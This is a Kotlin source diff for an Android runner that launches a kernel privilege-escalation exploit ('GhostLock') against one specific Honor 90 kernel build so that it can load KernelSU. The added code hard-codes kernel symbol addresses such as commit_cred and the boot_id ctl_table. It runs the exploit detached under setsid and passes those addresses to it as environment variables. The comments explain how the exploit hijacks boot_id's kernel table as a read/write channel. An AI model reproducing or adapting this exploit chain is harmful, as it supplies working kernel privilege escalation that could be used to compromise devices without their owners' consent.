@@ -38,7 +38,21 @@ class GhostLockScriptRunner(
         /** Exact uname -r of the device-verified Honor 90 target. */
         const val RELEASE = "5.10.236-android12-9-00006-g71f3aedc8b92-ab14427738"
 
+        /* Link+slide symbols for this target (exploit/.../target.h). We pass
+         * them explicitly because the prebuilt binary bakes LINK_BOOTID_CTL as
+         * the *stringified macro* "(0xffffffc008000000ULL + 0x28a7da0ULL)".
+         * strtoull() reads that as 0, so the emitted ksu_runtime.env would carry
+         * BOOTID_CTL_RT = bare slide (0x2db8200000) and kernelsu's
+         * restore_bootid() would blind-write a userspace-range address from
+         * kernel mode on init_module -> oops/hang/lockup. ksu_load_ko.sh
+         * resolves the same expression arithmetically and exports all three;
+         * this is the exact env it passes to the exploit. */
+        private const val LINK_COMMIT_CRED = "0xffffffc008186308"
+        private const val LINK_BOOTID_CTL = "0xffffffc00a8a7da0" // KIMAGE_TEXT_BASE + 0x28a7da0
+        private const val LINK_BOOTID_BUF = "0xffffffc00aa61bbd"
+
         private const val ASSET_DIR = "ghostlock"
+        private const val SETSID = "/system/bin/setsid"
         private const val BASE_DIR = "/data/local/tmp/lsprivilege"
         private const val TEMPLATE_NAME = "ksu_loader.tmpl"
         private const val LOCK_NAME = "ghostlock_active_run"
@@ -116,15 +130,32 @@ class GhostLockScriptRunner(
 
             val exploit = File(rundir, "exploit")
             val glLog = File(rundir, "gl.log")
-            ProcessBuilder(exploit.absolutePath)
+            /* ksu_load_ko.sh runs the exploit under setsid with stdin from
+             * /dev/null. Do the same: the chain outlives the Shizuku
+             * UserService (which exits as soon as this call returns), and a
+             * stray SIGHUP/SIGKILL to the walk's parked threads panics the
+             * kernel. */
+            val command = if (File(SETSID).canExecute()) {
+                listOf(SETSID, exploit.absolutePath)
+            } else {
+                listOf(exploit.absolutePath)
+            }
+            ProcessBuilder(command)
                 .directory(rundir)
                 .redirectErrorStream(true)
                 .redirectOutput(glLog)
+                .redirectInput(File("/dev/null"))
                 .apply {
-                    /* KSU_LOADER and the walk knobs are baked into the static
-                     * binary; only the per-run directory must be passed. */
+                    /* Mirror ksu_load_ko.sh's EXPLOIT_ENV: the walk knobs are
+                     * baked into the static binary, but the loader handoff
+                     * needs the runtime symbol links exported here (the baked
+                     * LINK_BOOTID_CTL is unusable, see the companion). */
+                    environment()["KSU_LOADER"] = "1"
                     environment()["KSU_RUNDIR"] = rundir.absolutePath
                     environment()["FLIP_SIG"] = "0"
+                    environment()["LINK_COMMIT_CRED"] = LINK_COMMIT_CRED
+                    environment()["LINK_BOOTID_CTL"] = LINK_BOOTID_CTL
+                    environment()["LINK_BOOTID_BUF"] = LINK_BOOTID_BUF
                     environment()["PATH"] = "/system/bin:/system/xbin:/vendor/bin"
                     environment()["TMPDIR"] = rundir.absolutePath
                 }
@@ -213,11 +244,11 @@ class GhostLockScriptRunner(
      * A crash or a dropped UserService can leave the exploit/loader alive with
      * the global boot_id hijacked. Two concurrent chains corrupt kernel memory,
      * so refuse a second run until the device reboots. The lock records the
-     * boot_id and is ignored automatically once the device has rebooted.
+     * boot stamp and is ignored automatically once the device has rebooted.
      */
     private fun acquireLock(rundir: File): Boolean {
         val lock = File(BASE_DIR, LOCK_NAME)
-        val currentBoot = bootId()
+        val currentBoot = bootStamp()
         if (lock.isFile) {
             val lines = runCatching { lock.readLines() }.getOrDefault(emptyList())
             val lockedDir = lines.getOrNull(0).orEmpty()
@@ -250,8 +281,19 @@ class GhostLockScriptRunner(
         if (lockedDir == rundir.absolutePath) runCatching { lock.delete() }
     }
 
-    private fun bootId(): String =
-        readText(File("/proc/sys/kernel/random/boot_id")).trim()
+    /**
+     * Boot identity from /proc/stat's btime, NOT /proc/sys/kernel/random/boot_id.
+     * The exploit hijacks boot_id's ctl_table.data as its R/W channel, so after
+     * the first walk every boot_id read returns arbitrary kernel memory — using
+     * it would report a reboot that never happened (and would let a second
+     * chain start against a live hijack, corrupting kernel state).
+     */
+    private fun bootStamp(): String = readText(File("/proc/stat"))
+        .lineSequence()
+        .firstOrNull { it.startsWith("btime ") }
+        ?.removePrefix("btime ")
+        ?.trim()
+        .orEmpty()
 
     private fun stage(rundir: File) {
         if (!rundir.isDirectory && !rundir.mkdirs()) {
@@ -307,7 +349,7 @@ class GhostLockScriptRunner(
         val glLog = File(rundir, "gl.log")
         val ksuLog = File(rundir, "ksu_load.log")
         val started = System.currentTimeMillis()
-        val bootId = bootId()
+        val bootStamp = bootStamp()
         var moduleAt = 0L
         var loaderDone = false
         var aborted = false
@@ -322,8 +364,8 @@ class GhostLockScriptRunner(
                 aborted = true
                 break
             }
-            if (bootId.isNotEmpty() &&
-                this@GhostLockScriptRunner.bootId().let { it.isNotEmpty() && it != bootId }
+            if (bootStamp.isNotEmpty() &&
+                this@GhostLockScriptRunner.bootStamp().let { it.isNotEmpty() && it != bootStamp }
             ) {
                 rebooted = true
                 break
